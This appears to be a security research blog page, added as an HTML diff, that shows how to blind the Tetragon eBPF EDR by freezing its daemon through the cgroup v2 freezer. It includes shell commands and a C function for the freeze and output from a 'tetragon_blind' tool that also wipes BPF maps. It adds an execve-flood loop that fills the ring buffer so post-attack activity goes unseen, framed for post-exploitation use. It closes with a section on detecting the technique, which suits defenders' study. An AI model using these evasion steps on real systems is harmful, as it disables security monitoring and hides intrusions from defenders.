@@ -1,0 +1,383 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#000000">
+  <meta name="description" content="Blinding Tetragon eBPF EDR using cgroup v2 freeze. Freezing the userspace daemon while BPF hooks keep running but nobody reads the events.">
+  <meta property="og:title" content="Blinding Tetragon with Cgroup Freeze">
+  <meta property="og:description" content="Exploiting cgroup v2 freeze to blind Tetragon's userspace daemon, rendering its eBPF telemetry pipeline useless despite LSM self-protection.">
+  <meta property="og:image" content="https://rootkit.zone/papers/blinding-tetragon/img/preview.png">
+  <meta property="og:url" content="https://rootkit.zone/papers/blinding-tetragon/">
+  <meta property="og:type" content="article">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Blinding Tetragon with Cgroup Freeze">
+  <meta name="twitter:image" content="https://rootkit.zone/papers/blinding-tetragon/img/preview.png">
+  <title>Blinding Tetragon with Cgroup Freeze | Rootkit Researchers</title>
+  <link rel="icon" href="../../assets/mark.png" type="image/png">
+  <link rel="stylesheet" href="../../assets/site.css">
+  <style>
+    .paper-meta {
+      display: flex;
+      flex-wrap: wrap;
+      gap: .3rem 1.5rem;
+      padding: .6rem 0;
+      border-bottom: 1px dashed var(--rule);
+      color: var(--muted);
+    }
+    body {
+      font-family: "Courier New", "Liberation Mono", monospace;
+      font-size: 1.05rem;
+      line-height: 1.7;
+    }
+    .paper-body {
+      max-width: 72ch;
+      padding-top: 1.5rem;
+    }
+    .paper-body h2 {
+      margin-top: 2.5rem;
+      margin-bottom: .6rem;
+      font-size: 1.35rem;
+      color: var(--accent);
+    }
+    .paper-body h3 {
+      margin-top: 1.8rem;
+      margin-bottom: .4rem;
+      font-size: 1.1rem;
+      font-weight: 400;
+      color: var(--ink);
+    }
+    .paper-body p { margin-top: .7rem; color: var(--ink); }
+    .paper-body p + p { margin-top: .7rem; }
+    .paper-body ul, .paper-body ol {
+      margin-top: .5rem;
+      padding-left: 1.5rem;
+      color: var(--ink);
+    }
+    .paper-body li { margin-top: .3rem; }
+    .paper-body pre,
+    .paper-body pre.diagram {
+      margin-top: .8rem;
+      padding: 1rem 0;
+      background: transparent;
+      border: none !important;
+      border-left: none !important;
+      overflow-x: hidden;
+      font-size: .875rem;
+      line-height: 1.55;
+    }
+    .paper-body code {
+      background: #0d0d0d;
+      padding: .1em .35em;
+      font-size: .9em;
+    }
+    .paper-body pre code {
+      background: none;
+      padding: 0;
+      font-size: inherit;
+    }
+    .paper-body img {
+      display: block;
+      max-width: 100%;
+      margin: 1rem 0;
+      border: 1px solid var(--rule);
+    }
+    .paper-body .img-caption {
+      margin-top: -.4rem;
+      margin-bottom: 1rem;
+      font-size: .85rem;
+      color: var(--muted);
+    }
+    .paper-body blockquote {
+      margin: 1rem 0;
+      padding: .6rem 1rem;
+      border-left: 3px solid var(--muted);
+      color: var(--muted);
+    }
+    .back-link {
+      display: inline-block;
+      margin-bottom: 1rem;
+      color: var(--muted);
+      text-decoration: none;
+    }
+    .back-link:hover { color: var(--accent); }
+  </style>
+</head>
+<body class="wrap">
+  <a class="skip-link" href="#main">Skip to content</a>
+
+  <header class="site-header">
+    <a class="wordmark" href="../../index.html"><span aria-hidden="true">[rr]</span> Rootkit Researchers</a>
+    <nav aria-label="Main navigation">
+      <a href="../../index.html" aria-current="page">Papers</a>
+      <a href="../../resources.html">Resources</a>
+      <a href="../../staffers.html">Staffers</a>
+      <a href="../../partners.html">Partners</a>
+      <a href="../../about.html">About</a>
+    </nav>
+  </header>
+
+  <main id="main">
+    <a class="back-link" href="../../index.html">&lt;- back to papers</a>
+    <h1>Blinding Tetragon with Cgroup Freeze</h1>
+    <div class="paper-meta">
+      <span>MatheuZ Security</span>
+      <span>2026-12-08</span>
+      <span>Linux / eBPF / EDR Evasion</span>
+    </div>
+
+    <article class="paper-body">
+
+      <h2>Introduction</h2>
+
+      <p>Tetragon is a security observability and runtime control system which uses eBPF, maintained by Isovalent (now part of Cisco). It can utilize kprobes, tracepoints, and LSM hooks to observe processes, files, networking, and a process' privileges and it is now the de facto Kubernetes runtime observation system.</p>
+
+      <p>In this article I'll show how to fully evade Tetragon by exploiting the cgroup v2 freezer, a genuine kernel feature which can freeze all threads within a process. Whilst Tetragon does provide LSM-based BPF programs to prevent <code>BPF_LINK_DETACH</code> from occurring, thus protecting its BPF hooks, it does not secure the userspace daemon which analyzes data produced by these hooks.</p>
+
+      <p>Freeze the Tetragon daemon and no one will analyze the data, the observation functionality is then lost.</p>
+
+      <h2>How Tetragon Works</h2>
+
+      <p>Tetragon is based on the typical dual part eBPF EDR architecture.</p>
+
+      <p><b>Kernel.</b> BPF programs are linked to kernel functions via kprobes, tracepoints and optionally LSM hooks. These then execute within the kernel at function invocation. Data relating to processes and their arguments/return codes is then stored in shared memory, mainly within a BPF ring buffer (<code>tg_rb_events</code>, 8MB by default) together with a number of hash and/or LRU maps.</p>
+
+      <p><b>Userspace.</b> The <code>tetragon</code> daemon reads from the ring buffer using <code>bpf_ringbuf_poll()</code> and <code>epoll</code>. It then parses and merges the events with process information obtained from <code>execve_map</code>, applies policy and publishes events externally (for example to Hubble and/or SIEMs) via gRPC.</p>
+
+<pre><code>
+                     .________________________.
+                     |     KERNEL SPACE        |
+                     |                         |
+                     |  BPF programs:          |
+                     |                         |      .--------------------.
+                     |  kprobe sys_execve  ----+----->| tg_rb_events       |
+                     |  kprobe sys_openat  ----+----->| ringbuf (8MB)      |---.
+                     |  kprobe tcp_connect ----+----->|                    |   |
+                     |  raw_tp event_execve ----'      '--------------------'   |
+                     |                                                    |   |
+                     |  lsm restrict_filesystem       .--------------------.   |
+                     |  (blocks BPF_LINK_DETACH)      | execve_map         |   |
+                     |                                | tcpmon_map         |---+
+                     |                                | tg_conf_map        |   |
+                     |                                '--------------------'   |
+                     '________________________'                                |
+                                                                               |
+                     .________________________.                                |
+                     |     USER SPACE          |     bpf_ringbuf_poll()        |
+                     |                         |<------------------------------'
+                     |  tetragon daemon        |
+                     |    |                    |
+                     |    +-- deserialize      |
+                     |    +-- merge execve_map |
+                     |    +-- apply policy     |
+                     |    '-- export (gRPC) ---------> Hubble / SIEM / Grafana
+                     |                         |
+                     '________________________'
+</code></pre>
+
+      <p>When a userspace daemon is not processing events the ring buffer will become full and begin to drop events. Whilst the BPF programs continue to run and output events there is no outlet for them.</p>
+
+      <h2>Cgroup Freeze Internals</h2>
+
+      <p>A cgroup v2 freezer was added in Linux 5.2. Unlike SIGSTOP which transitions a process to <code>TASK_STOPPED</code> and can be reversed with SIGCONT by any sufficiently privileged process, cgroup freezing is handled by the scheduler and controlled solely through the cgroup filesystem. If the <code>cgroup.freeze</code> flag is set to <code>1</code> then the kernel adds the <code>TASK_FROZEN</code> flag to all the tasks within that cgroup. The scheduler then ceases to schedule these tasks.</p>
+
+      <p>Characteristics:</p>
+
+      <ul>
+        <li>Freezing cannot be handled, trapped or disregarded by a process</li>
+        <li>As no signal is raised there are no associated handlers</li>
+        <li>A process continues to exist (PID is valid and <code>/proc/&lt;pid&gt;</code> can be viewed)</li>
+        <li>As no crash is recognised by systemd, no restarting of the process occurs</li>
+        <li>Unfreezing can easily be achieved by changing <code>cgroup.freeze</code> to <code>0</code> and the process can then continue</li>
+      </ul>
+
+      <p>Userspace can easily freeze a process:</p>
+
+<pre><code>// 1. create a new cgroup
+mkdir /sys/fs/cgroup/tblind-&lt;pid&gt;
+
+// 2. move the target process into it
+echo &lt;pid&gt; > /sys/fs/cgroup/tblind-&lt;pid&gt;/cgroup.procs
+
+// 3. freeze the cgroup
+echo 1 > /sys/fs/cgroup/tblind-&lt;pid&gt;/cgroup.freeze</code></pre>
+
+      <p>In C, the implementation is minimal:</p>
+
+<pre><code>static int freeze_pid_v2(pid_t pid, char *cgpath, size_t cgpath_sz)
+{
+    snprintf(cgpath, cgpath_sz, "%s/%s-%d",
+             "/sys/fs/cgroup", "tblind", (int)pid);
+
+    // create the cgroup directory
+    if (mkdir(cgpath, 0755) < 0 && errno != EEXIST)
+        return -1;
+
+    // move the target process into it
+    char p[256];
+    snprintf(p, sizeof(p), "%s/cgroup.procs", cgpath);
+    char pidbuf[32];
+    snprintf(pidbuf, sizeof(pidbuf), "%d\n", (int)pid);
+    write_file(p, pidbuf);
+
+    // freeze
+    snprintf(p, sizeof(p), "%s/cgroup.freeze", cgpath);
+    write_file(p, "1\n");
+
+    return 0;
+}</code></pre>
+
+      <p>All threads for that PID are then stopped. Although the process is not terminated it is now stalled. It can still be seen by <code>ps</code> and <code>/proc/&lt;pid&gt;/status</code> tells us of its status. However, no processing takes place.</p>
+
+      <h2>Why This Breaks Tetragon</h2>
+
+      <p>A frozen Tetragon daemon will not:</p>
+
+      <ul>
+        <li>Poll for new events on <code>tg_rb_events</code></li>
+        <li>Work through its gRPC stream of events</li>
+        <li>Answer the <code>tetra getevents</code> CLI command</li>
+        <li>Analyse and enforce TracingPolicy</li>
+        <li>Redeploy hooks and reconfigure</li>
+      </ul>
+
+      <p>Whilst a process is hooked by BPF programs, each hooked syscall causes the BPF programs to run and events are recorded into a ring buffer. The ring buffer has a size of 8MB. Typically on a busy system it will fill within seconds or minutes. When this occurs, <code>bpf_ringbuf_reserve()</code> will return NULL and so new events are unceremoniously discarded.</p>
+
+      <p>Tetragon's self protection mechanism is an LSM (<code>restrict_filesystem</code>, program id 41 in our testing) which prevents the <code>BPF_LINK_DETACH</code> action. However we are not manipulating BPF links, we are simply freezing the process which consumes data from them. So this protection mechanism is therefore entirely irrelevant.</p>
+
+      <h2>Attack</h2>
+
+      <p>Ubuntu with installed Tetragon, 6.x kernel and cgroups v2 activated (standard on modern distros), and root access on host.</p>
+
+      <h3>1. Check that Tetragon is running</h3>
+
+      <p>Active running service: tetragon</p>
+
+      <img src="img/1.png" alt="systemctl status tetragon showing the service active and running">
+      <p class="img-caption">Tetragon is running (PID 1383) and ready to receive events.</p>
+
+      <h3>2. Normal behaviour</h3>
+
+      <p>Use of <code>tetra getevents -o compact</code>. Tetragon monitors and records all host behaviour including, for example, <code>cat /etc/shadow</code>, <code>whoami</code> and <code>ls</code>, and their child processes.</p>
+
+      <img src="img/2.png" alt="tetra getevents showing process events for cat, whoami, ls">
+      <p class="img-caption">Tetragon monitors and records all process behaviour, executable name, command line and exit code.</p>
+
+      <h3>3. EDR fingerprinting</h3>
+
+      <p>Prior to attack, it is important to determine both which eBPF based EDR is in operation, and which BPF items it utilises. The <code>edr_fin</code> utility in <a href="https://github.com/MatheuZSecurity/Furtex">Furtex</a> provides a list of BPF maps and programs. These are analysed and compared with known EDR profiles to determine the EDR type.</p>
+
+      <img src="img/3.png" alt="edr_fin output showing Tetragon score 60">
+      <p class="img-caption"><code>edr_fin</code> identifies that Tetragon is present (with score 60). Also shown is the LSM BPF program which is part of Tetragon's own BPF link defence mechanism.</p>
+
+      <p>Analysis of BPF programs used by Tetragon exposes its hooking capabilities:</p>
+
+      <img src="img/4.png" alt="prog_recon showing kprobe and raw_tracepoint programs">
+      <p class="img-caption"><code>prog_recon</code> with maps option, showing the Tetragon BPF programs for monitoring: kprobes (event_exit_acct and event_wake_up_n), and raw tracepoints (event_execve). Maps are also displayed.</p>
+
+      <p>Maps are used by Tetragon to hold and queue events:</p>
+
+      <img src="img/5.png" alt="map_recon showing all Tetragon BPF maps">
+      <p class="img-caption">There are 37 BPF maps. These include: execve_map (value size 904 bytes, 32768 entries), tg_rb_events (8MB ringbuf), and tcpmon_map (perf_event_array).</p>
+
+      <h3>4. Daemon blinding</h3>
+
+      <p>The <code>tetragon_blind</code> utility carries out the following actions:</p>
+
+      <ol>
+        <li>Create a cgroup, add the Tetragon PID to this group and activate freezing (set <code>cgroup.freeze=1</code>)</li>
+        <li>Attempt to unhook BPF monitoring using <code>BPF_LINK_DETACH</code></li>
+        <li>Clear BPF maps by looping through hash and LRU map types and removing their contents</li>
+      </ol>
+
+<pre><code>$ sudo ./tetragon_blind blind tetragon
+[*] tetragon_blind sequence for 'tetragon'
+[1] freezing pid 1383 ... ok (/sys/fs/cgroup/tblind-1383)
+[2] detaching all monitoring BPF links ... 0 detached
+[3] wiping BPF event maps ... 11 maps wiped
+[*] 'tetragon' remains frozen at /sys/fs/cgroup/tblind-1383
+    to thaw: tetragon_blind thaw 'tetragon'
+[+] done - EDR blind</code></pre>
+
+      <p>Notably, no BPF links were detached. The LSM BPF program (<code>restrict_filesystem</code>) was effective in defence against <code>BPF_LINK_DETACH</code>. Although the BPF defence is functional, this is irrelevant since the daemon has been frozen at process level.</p>
+
+      <p>Eleven BPF maps were wiped. This removes process related information from both hash and LRU maps (such as execve_map, tg_execve_joined, tg_cgtracker, tg_parents_bin etc). The ringbuf cannot be wiped using BPF system calls, but as there is no consumer, data will fill the ringbuf and automatically result in event loss.</p>
+
+      <h3>5. Confirm blinding</h3>
+
+      <img src="img/6.png" alt="tetragon_blind output and tetra getevents showing no new events">
+      <p class="img-caption">Upper terminal: Pre and post-attack behaviour (including sudo cat /etc/shadow). Lower terminal: tetra getevents only displays events up to prior to blinding. Post-freeze behaviour (whoami and cat /etc/shadow) is therefore not visible.</p>
+
+      <p>Trying to directly interrogate the sensor results in an error:</p>
+
+<pre><code>$ sudo tetra getevents -o compact
+failed to call GetEvents: exceeded max retries:
+  after 2 attempts: rpc error: code = Unavailable
+  desc = connection error: desc = "failed to read server preface:
+  raw-read unix @->/var/run/tetragon/tetragon.sock-dir-.../tetragon.sock:
+  network connection closed"</code></pre>
+
+      <p>The gRPC socket has closed. Consequently the daemon is unable to accept connections, analyse events or share event data. Activity within this timeframe is entirely hidden from the sensor.</p>
+
+      <h3>6. Log file analysis</h3>
+
+      <img src="img/7.png" alt="cat /var/log/tetragon/tetragon.log showing last events before freeze">
+      <p class="img-caption">Above: Post-attack behaviour including sudo cat /etc/shadow, ls / and whoami/id. Below: tetra getevents solely displays behaviour relating to the tetragon_blind command. Again nothing is shown post-freeze. The Tetragon log file corroborates this.</p>
+
+      <h3>Un-blinding</h3>
+
+      <p>The following un-blinds the sensor:</p>
+
+<pre><code>$ sudo ./tetragon_blind thaw tetragon
+[+] un-froze 'tetragon' (pid 1383)</code></pre>
+
+      <p>The daemon is re-activated and continues to analyse events as usual. Unfortunately, if during the freezing period the ringbuf became full then data from this period is irretrievably lost. Whilst the BPF programs continued to produce events they were written to a full ringbuf and so were silently discarded.</p>
+
+      <p>To guarantee that no events remain in the ringbuf prior to un-blinding, an event deluge is used to cause it to fill:</p>
+
+<pre><code>// produce 5000+ simple execve events to fill 8MB ringbuf
+for i in $(seq 1 5000); do /bin/true; done
+
+// then un-blind - tetragon will only analyse the tail end of this
+// deluge and will ignore your behaviour
+sudo ./tetragon_blind thaw tetragon</code></pre>
+
+      <h2>Architecture issue</h2>
+
+      <p>Whilst not a bug, this is an architectural issue within an eBPF EDR.</p>
+
+      <p>All eBPF based security tools have a common architecture where BPF programs produce events which are consumed by a daemon process in userspace. This is just another Linux process and is therefore subject to all normal process control mechanisms, including signals, cgroups, OOM kill and CPU scheduling.</p>
+
+      <p>Tetragon accurately recognised its BPF program hooks as a point of attack and had successfully implemented an LSM based solution to prevent <code>BPF_LINK_DETACH</code>, and we were unable to remove a BPF link using this method. However the solution was applied at the incorrect level, and rather than attacking the hook itself the attack seeks to disable the daemon.</p>
+
+      <p>Other major eBPF based EDRs on the market share this same daemon/ringbuf architecture and are therefore equally susceptible to daemon stalling via cgroup freeze.</p>
+
+      <p>Fundamentally there is no kernel level enforcement to ensure that the daemon continues to run and consume events. BPF programs are unaware if the daemon has stalled and they continue to add events to the ring buffer, and once this is full events are quietly discarded.</p>
+
+      <h2>Detection</h2>
+
+      <p>It can be detected, however this involves actively looking for cgroup freezes. This can be achieved through:</p>
+
+      <ul>
+        <li><b>Auditing</b> watching for <code>mkdir</code> system call activity on <code>/sys/fs/cgroup/</code> and for writing to <code>cgroup.freeze</code>. The attacker will need to establish a cgroup and then write to its <code>cgroup.freeze</code> file</li>
+        <li><b>cgroup.events</b> each cgroup has a <code>cgroup.events</code> file which lists the freeze state (0/1). Again a third party can monitor this file for the EDR's cgroup</li>
+        <li><b>BPF</b> attaching a bespoke BPF programme to the <code>cgroup:cgroup_freeze</code> tracepoint enables a BPF programme to analyse freeze activity. As this is kernel space based, this analysis is unaffected by the daemon freezing, therefore this provides the most effective means of detection</li>
+        <li><b>Heartbeat</b> a third party process or a further BPF programme can analyse a daemon's last event timestamp and provide an alert if this differs from the current time by more than a defined value</li>
+      </ul>
+
+      <h2>Conclusion</h2>
+
+      <p>The cgroup v2 freezer offers a clean and easily reversible method of disabling eBPF based EDRs. It works at a level lower than that protected by EDRs. Although the LSM hooks preventing un-linking work well at their level, they fail to account for userspace consumers.</p>
+
+      <p>This method does require root level permissions, therefore it is applicable in post-exploitation situations where the attacker has already escalated privileges. And precisely in such situations, where EDR data gathering is most pertinent, we can disable the EDR without generating kernel oopses, without causing systemd to reload and without affecting BPF.</p>
+
+      <p>These tools are included within <a href="https://github.com/MatheuZSecurity/Furtex">Furtex</a>, an open-source Linux post-exploitation and evasion research project.</p>
+
+    </article>
+  </main>
+
+  <footer class="site-footer">
+    <a href="https://github.com/RootkitResearch">GitHub</a>
+  </footer>
+</body>
+</html>
